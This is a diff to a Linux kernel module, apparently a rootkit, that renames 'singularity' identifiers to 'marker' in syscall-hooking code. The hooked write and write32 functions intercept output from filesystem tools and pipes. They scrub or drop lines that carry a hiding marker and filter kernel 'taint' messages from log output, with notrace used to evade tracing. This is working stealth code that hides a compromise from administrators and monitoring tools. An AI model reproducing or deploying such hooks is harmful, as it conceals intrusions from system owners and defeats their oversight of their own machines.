@@ -90,7 +90,7 @@ static notrace bool buffer_has_taint(const char *buf, size_t len)
     return memmem_ci(buf, len, "taint", 5) != NULL;
 }
 
-static notrace bool buffer_has_singularity(const char *buf, size_t len)
+static notrace bool buffer_has_marker(const char *buf, size_t len)
 {
     if (!buf || len == 0)
         return false;
@@ -247,7 +247,7 @@ static notrace void sanitize_fs_tool_buffer_inplace(char *buf, size_t len)
     }
 }
 
-static notrace ssize_t filter_singularity_lines(char *buf, size_t len)
+static notrace ssize_t filter_marker_lines(char *buf, size_t len)
 {
     char *out;
     size_t out_len = 0;
@@ -275,7 +275,7 @@ static notrace ssize_t filter_singularity_lines(char *buf, size_t len)
         line_end = i;
         line_len = line_end - line_start;
         
-        if (buffer_has_singularity(buf + line_start, line_len))
+        if (buffer_has_marker(buf + line_start, line_len))
             skip_line = true;
         
         if (!skip_line && line_len > 0) {
@@ -576,7 +576,7 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     ssize_t filtered_len;
     ssize_t ret;
     bool needs_taint_filter;
-    bool needs_singularity_filter;
+    bool needs_marker_filter;
     bool is_fs_tool;
     bool is_pipe;
     size_t original_count;
@@ -618,15 +618,15 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
 
     needs_taint_filter = buffer_has_taint(kernel_buf, count) && 
                          is_kernel_log_output(kernel_buf, count);
-    needs_singularity_filter = buffer_has_singularity(kernel_buf, count) &&
+    needs_marker_filter = buffer_has_marker(kernel_buf, count) &&
                                (is_fs_tool || is_pipe);
 
-    if (!needs_taint_filter && !needs_singularity_filter) {
+    if (!needs_taint_filter && !needs_marker_filter) {
         kvfree(kernel_buf);
         return original_write(regs);
     }
 
-    if (needs_singularity_filter && is_fs_tool && !is_pipe) {
+    if (needs_marker_filter && is_fs_tool && !is_pipe) {
         sanitize_fs_tool_buffer_inplace(kernel_buf, count);
         
         if (copy_to_user(user_buf, kernel_buf, count)) {
@@ -638,8 +638,8 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
         return original_write(regs);
     }
 
-    if (needs_singularity_filter && is_pipe) {
-        filtered_len = filter_singularity_lines(kernel_buf, count);
+    if (needs_marker_filter && is_pipe) {
+        filtered_len = filter_marker_lines(kernel_buf, count);
         
         if (filtered_len == 0) {
             kvfree(kernel_buf);
@@ -686,7 +686,7 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
     ssize_t filtered_len;
     ssize_t ret;
     bool needs_taint_filter;
-    bool needs_singularity_filter;
+    bool needs_marker_filter;
     bool is_fs_tool;
     bool is_pipe;
     size_t original_count;
@@ -728,15 +728,15 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
 
     needs_taint_filter = buffer_has_taint(kernel_buf, count) && 
                          is_kernel_log_output(kernel_buf, count);
-    needs_singularity_filter = buffer_has_singularity(kernel_buf, count) &&
+    needs_marker_filter = buffer_has_marker(kernel_buf, count) &&
                                (is_fs_tool || is_pipe);
 
-    if (!needs_taint_filter && !needs_singularity_filter) {
+    if (!needs_taint_filter && !needs_marker_filter) {
         kvfree(kernel_buf);
         return original_write32(regs);
     }
 
-    if (needs_singularity_filter && is_fs_tool && !is_pipe) {
+    if (needs_marker_filter && is_fs_tool && !is_pipe) {
         sanitize_fs_tool_buffer_inplace(kernel_buf, count);
         
         if (copy_to_user(user_buf, kernel_buf, count)) {
@@ -748,8 +748,8 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
         return original_write32(regs);
     }
 
-    if (needs_singularity_filter && is_pipe) {
-        filtered_len = filter_singularity_lines(kernel_buf, count);
+    if (needs_marker_filter && is_pipe) {
+        filtered_len = filter_marker_lines(kernel_buf, count);
         
         if (filtered_len == 0) {
             kvfree(kernel_buf);
